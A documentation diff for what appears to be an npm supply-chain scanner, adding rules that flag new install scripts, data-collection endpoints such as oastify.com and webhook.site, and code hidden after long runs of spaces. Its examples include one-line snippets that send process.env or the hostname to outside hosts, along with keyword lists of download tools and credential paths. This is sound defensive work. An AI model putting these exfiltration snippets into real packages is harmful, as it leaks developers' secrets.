@@ -111,6 +111,13 @@ Weak on their own; they add up with other signals.
 - **Legitimate when:** native packages that compile or download binaries (`esbuild`, `sharp`, `bcrypt`), `husky`, `core-js`.
 - **What to do:** read the script. In an update, a **new** script in a package that never had one is the most classic sign of a stolen account.
 
+### `new-install-script`
+**30 points.** On an update: the new version has an install script and the previous one had none. It adds to `install-script`, so it comes out as HIGH.
+
+- **Example:** the attacks on Toptal and `is` (2025) and on `vant` (2024) and several Shai-Hulud versions only added a `preinstall`/`postinstall` to packages that never had one.
+- **Legitimate when:** a native package starts compiling or downloading a binary (it happened about 7 times in 3 years across the 1,500 most downloaded packages, such as `@tailwindcss/oxide` and `@parcel/watcher`).
+- **What to do:** read the script and the changelog. If the change is not announced, treat it as a stolen account.
+
 ### `install-script-dangerous`
 **20 points.** The install script downloads or runs commands or packages: `curl`, `wget`, `| sh`, `powershell`, `npx`, `npm install`, `crontab`, `npm publish`, `trufflehog`…
 
@@ -181,6 +188,13 @@ Weak on their own; they add up with other signals.
 - **Example:** `https.request({ host: "collector.invalid" }).end(JSON.stringify(process.env))`.
 - **Legitimate when:** SDKs that read their own key (`process.env.STRIPE_KEY`) and call their own API. Reading a variable chosen at runtime (`process.env[name]`, as axios does with `HTTP_PROXY`) only counts if the file also names a secret, such as `"NPM_TOKEN"`.
 - **What to do:** see which variables are read and where they go. Sending the whole environment out is never legitimate.
+
+### `exfil-endpoint`
+**40 points.** The code, or the install script, references a service that only exists to receive data: Burp Collaborator and `oastify.com`, interactsh and `oast.*`, `webhook.site`, `requestbin`, `pipedream.net`, `canarytokens`, `dnslog.cn`, `ceye.io` or a Discord webhook with an id.
+
+- **Example:** `https.get("https://" + os.hostname() + ".x1y2.oastify.com")`, the pattern of hundreds of *dependency confusion* packages.
+- **Legitimate when:** almost never: none of the 3,000 legitimate packages tested references these services. Security testing tools may.
+- **What to do:** do not install it. Check what is sent; it is usually the machine name, user, folder and sometimes environment variables.
 
 ### `sensitive-path`
 **25 points.** The code refers to credential files: `~/.ssh`, `id_rsa`, `~/.npmrc`, `~/.aws`, `~/.kube`, `~/.gnupg`, `.git-credentials`, `.bash_history`.
@@ -273,6 +287,13 @@ The **Shai-Hulud** pattern (2025): with the npm token of whoever installed it, t
 **10 points.** Long base64 or hex strings, or high-entropy strings. Only counts when there is no `obfuscation`.
 
 - **Legitimate when:** common: data tables, fonts, WebAssembly and embedded images.
+
+### `hidden-code`
+**40 points.** A statement starts after 150 or more spaces on the same line: it is off screen in the editor and in the GitHub diff. Spaces inside a string do not count.
+
+- **Example:** the attack on `@react-native-aria` and `@gluestack-ui` (2025) put the malicious code at the end of a legitimate line, after hundreds of spaces.
+- **Legitimate when:** it was not seen in any of the 3,000 legitimate packages tested.
+- **What to do:** open the file and scroll the line to the end.
 
 ### `too-deep`
 **10 points.** The file is nested too deeply for AST analysis and was read as text only. What the text shows scores separately.
